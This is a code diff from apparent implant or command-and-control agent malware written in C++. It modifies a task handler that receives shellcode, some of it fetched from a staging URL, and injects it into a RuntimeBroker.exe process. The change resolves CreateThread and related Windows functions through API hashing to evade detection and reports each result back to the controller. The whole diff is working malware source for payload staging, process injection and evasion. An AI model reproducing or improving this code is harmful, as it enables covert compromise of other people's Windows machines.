@@ -95,6 +95,13 @@ MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
 
 static bool TaskHandler(AgentConfig &cfg, const Json &task) {
 
+        PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL,false);
+        if(!k32) return false;
+        pCreateThread         MyCreateThread         = (pCreateThread)        GetExportByHash(k32, H_CREATETHREAD);
+        pWaitForSingleObject  MyWaitForSingleObject  = (pWaitForSingleObject) GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
+        pCloseHandle          MyCloseHandle          = (pCloseHandle)         GetExportByHash(k32, H_CLOSEHANDLE);
+
+
     if (task.contains(MyString("stage_url"))) {
         const Json& su = task[MyString("stage_url")];
         if (!su.is_object()) {
@@ -125,11 +132,17 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
             return false;
         }
 
-        if (!LocalShellcodeInject(sc.shellcode)) {
-            ReportResult(cfg, MyString("stage_url: inject failed"));
+        MyWString path1 = L"C:\\Windows\\System32\\RuntimeBroker.exe";
+        ThreadConfig* tcfg1 = new ThreadConfig();
+        tcfg1->shellcode = &sc.shellcode;
+        tcfg1->targetPath = &path1;
+        HANDLE h1 = MyCreateThread(nullptr, 0, PayloadThread, tcfg1, 0, nullptr);
+        if(!h1){
+            delete tcfg1;
+            ReportResult(cfg, MyString("CreateThread failed"));
             return false;
         }
-
+        MyCloseHandle(h1);
         ReportResult(cfg, MyString("stage_url: injected"));
         return true;
     }
@@ -156,22 +169,18 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
             ReportResult(cfg, MyString("shellcode empty"));
             return false;
         }
-        PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL,false);
-        if(!k32) return false;
-        pCreateThread         MyCreateThread         = (pCreateThread)        GetExportByHash(k32, H_CREATETHREAD);
-        pWaitForSingleObject  MyWaitForSingleObject  = (pWaitForSingleObject) GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
-        pCloseHandle          MyCloseHandle          = (pCloseHandle)         GetExportByHash(k32, H_CLOSEHANDLE);
+ 
         MyWString path = L"C:\\Windows\\System32\\RuntimeBroker.exe";
         ThreadConfig* tcfg = new ThreadConfig();
         tcfg->shellcode = &shellcode;
         tcfg->targetPath = &path;
         HANDLE h = MyCreateThread(nullptr, 0, PayloadThread, tcfg, 0, nullptr);
-        if(h){
-            MyWaitForSingleObject(h,INFINITE);
-            MyCloseHandle(h);
+        if(!h){
             delete tcfg;
-            
+            ReportResult(cfg, MyString("CreateThread failed"));
+            return false;
         }
+        MyCloseHandle(h);
         ReportResult(cfg, MyString("shellcode completed"));
         return true;
     }
